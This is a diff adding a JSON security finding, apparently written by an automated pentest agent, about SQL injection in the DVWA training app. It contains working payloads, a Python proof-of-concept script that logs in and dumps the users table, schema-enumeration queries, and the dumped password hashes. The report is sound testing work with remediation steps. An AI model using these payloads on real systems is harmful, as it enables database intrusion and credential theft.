@@ -1,0 +1,47 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in DVWA SQL Injection page (id parameter) enabling full users-table credential dump",
+    "severity": "medium",
+    "timestamp": "2026-12-12 00:20:46 UTC",
+    "description": "The `id` GET parameter on the DVWA SQL Injection page (`/vulnerabilities/sqli/`, security level Low) is concatenated directly into a MariaDB query without sanitization or parameterization. An authenticated attacker can inject SQL and use a UNION-based payload to dump the entire `users` table, including all account usernames and password hashes.",
+    "impact": "Complete disclosure of the application's user credential store: all 5 accounts (admin, gordonb, 1337, pablo, smithy) with their password hashes (MD5) were extracted in a single request. Because the same `admin` account shares the hash `5f4dcc3b5aa765d61d8327deb882cf99` with `smithy`, credential reuse is evident, and the database can be enumerated further via `information_schema`. In a real deployment this grants account takeover of every application user and full read access to the underlying database.",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "At security level Low, the page handler in `/var/www/html/vulnerabilities/sqli/source/low.php` takes `$_GET['id']` and interpolates it into a query like `SELECT first_name, last_name FROM users WHERE user_id = '$id'` via `mysqli_query` with no escaping or use of prepared statements. The application's error output confirms the injection reaches the database: submitting `1'` returns `You have an error in your SQL syntax; check the manual that corresponds to your MariaDB server version for the right syntax to use near ''1''' at line 1 in /var/www/html/vulnerabilities/sqli/source/low.php:11` with a stack trace. Because the query output (first name, surname) is rendered directly in the response, UNION-based extraction works without blind techniques. Injecting `' UNION SELECT user, password FROM users#` closes the original string literal, appends a second SELECT whose columns align with the two output columns, and comments out the remainder of the original query — the page then prints every row of the injected result set. The `information_schema.tables` enumeration additionally confirmed the active database schema `dvwa` with tables `users`, `guestbook`, `security_log`, and `access_log`, demonstrating the injection is not limited to the queried table.",
+    "poc_description": "1. Log in to DVWA with the provided admin credentials and confirm security level Low.\n2. Open the SQL Injection page and submit a benign lookup (`id=1`) to capture the baseline single-row response.\n3. Submit `1'` to confirm injection — the app returns a raw MariaDB syntax error referencing `source/low.php:11`.\n4. Submit `1' OR '1'='1'#` to confirm boolean tautology injection (all 5 rows returned).\n5. Submit `' UNION SELECT table_schema, table_name FROM information_schema.tables#` to enumerate schemas and identify the `dvwa`.`users` table.\n6. Submit the final payload `' UNION SELECT user, password FROM users#` — the response dumps every username and password hash from the `users` table.",
+    "poc_script_code": "```python\nimport re, requests\n\nBASE = \"http://host.docker.internal:4280\"\ns = requests.Session()\n\n# 1. Authenticate as the provided admin user\npage = s.get(BASE + \"/login.php\", timeout=10).text\ntoken = re.search(r\"name='user_token'\\s+value='([a-f0-9]+)'\", page).group(1)\ns.post(BASE + \"/login.php\", data={\"username\": \"admin\", \"password\": \"password\",\n                                  \"Login\": \"Login\", \"user_token\": token}, timeout=10)\n\n# 2. Baseline: normal lookup returns one row\nr = s.get(BASE + \"/vulnerabilities/sqli/\", params={\"id\": \"1\", \"Submit\": \"Submit\"}, timeout=10)\nprint(re.findall(r\"<pre>(.*?)</pre>\", r.text, re.S))  # 1 row: admin\n\n# 3. Final payload: UNION-based extraction of the users table\nPAYLOAD = \"' UNION SELECT user, password FROM users#\"\nr = s.get(BASE + \"/vulnerabilities/sqli/\", params={\"id\": PAYLOAD, \"Submit\": \"Submit\"}, timeout=10)\nfor block in re.findall(r\"<pre>(.*?)</pre>\", r.text, re.S):\n    print(re.sub(r\"<br\\s*/?>\", \" | \", block))\n# -> admin | 5f4dcc3b5aa765d61d8327deb882cf99 ... (all 5 accounts)\n```",
+    "remediation_steps": "Replace the string-concatenated query with a prepared statement that binds the `id` value as a parameter (e.g. `mysqli::prepare` with `bind_param('s', $id)`), so user input is never parsed as SQL. Validate that `id` is an integer before use, and apply the same change to every module that builds SQL from request input rather than fixing only this page. Enforce least-privilege database credentials for the web user so a successful injection cannot read credential tables. These steps correspond to raising the DVWA security level, but the underlying fix is parameterization, not input escaping.",
+    "evidence": "Raw HTTP response (HTTP 200, `Server: nginx/1.30.6`, `Content-Type: text/html;charset=utf-8`, Content-Length 5491) to `GET /vulnerabilities/sqli/?id=' UNION SELECT user, password FROM users%23&Submit=Submit` — result blocks verbatim from the response body:\n\n```html\n<pre>ID: ' UNION SELECT user, password FROM users#<br />First name: admin<br />Surname: 5f4dcc3b5aa765d61d8327deb882cf99</pre>\n<pre>ID: ' UNION SELECT user, password FROM users#<br />First name: gordonb<br />Surname: e99a18c428cb38d5f260853678922e03</pre>\n<pre>ID: ' UNION SELECT user, password FROM users#<br />First name: 1337<br />Surname: 8d3533d75ae2c3966d7e0d4fcc69216b</pre>\n<pre>ID: ' UNION SELECT user, password FROM users#<br />First name: pablo<br />Surname: 0d107d09f5bbe40cade3de5c71e9e9b7</pre>\n<pre>ID: ' UNION SELECT user, password FROM users#<br />First name: smithy<br />Surname: 5f4dcc3b5aa765d61d8327deb882cf99</pre>\n```\n\nBaseline control (`GET /vulnerabilities/sqli/?id=1&Submit=Submit`) returned a single row (`ID: 1 First name: admin Surname: admin`), confirming the multi-row credential output is produced solely by the injected payload. All exchanges were captured through the intercepting proxy (request ids 23/29/40 baseline, 41 error probe, 42 boolean, 43 schema enumeration, 44 final payload).",
+    "assumptions": "Testing performed at DVWA security level Low and authenticated as the standard admin account (admin/password), per the lab's configuration. The injection point and absence of sanitization are properties of the low.php source path confirmed by the stack trace; higher security levels add escaping that would mitigate this specific payload.",
+    "counterevidence": "Actively looked for mitigations: no input sanitization or parameterization on the vulnerable path (the single quote produces a raw MariaDB syntax error, and UNION-based extraction returns data — a prepared statement or escaping layer would have blocked both); no WAF or query filtering observed (the attack page even discloses the source file and stack trace); authentication is required to reach the page, which limits who can exploit it but does not prevent the injection itself. The deliberate-vulnerable-lab context is noted but does not negate the demonstrated flaw.",
+    "confidence": "high",
+    "severity_change_conditions": "Confirmation that this instance is reachable by unauthenticated or less-privileged users (e.g. the page were exposed without the login gate) would raise severity to critical; conversely, evidence that a WAF or query-level filter blocks UNION syntax in a production deployment would lower it.",
+    "fix_effort": "low",
+    "cvss": 6.5,
+    "cvss_breakdown": {
+      "attack_complexity": "L",
+      "attack_vector": "N",
+      "availability": "N",
+      "confidentiality": "H",
+      "integrity": "N",
+      "privileges_required": "L",
+      "scope": "U",
+      "user_interaction": "N"
+    },
+    "endpoint": "/vulnerabilities/sqli/",
+    "method": "GET",
+    "cwe": "CWE-89",
+    "http_exchange_ids": [
+      "23",
+      "29",
+      "40",
+      "41",
+      "42",
+      "43",
+      "44"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "f975086d",
+    "agent_name": "Root Agent"
+  }
+]
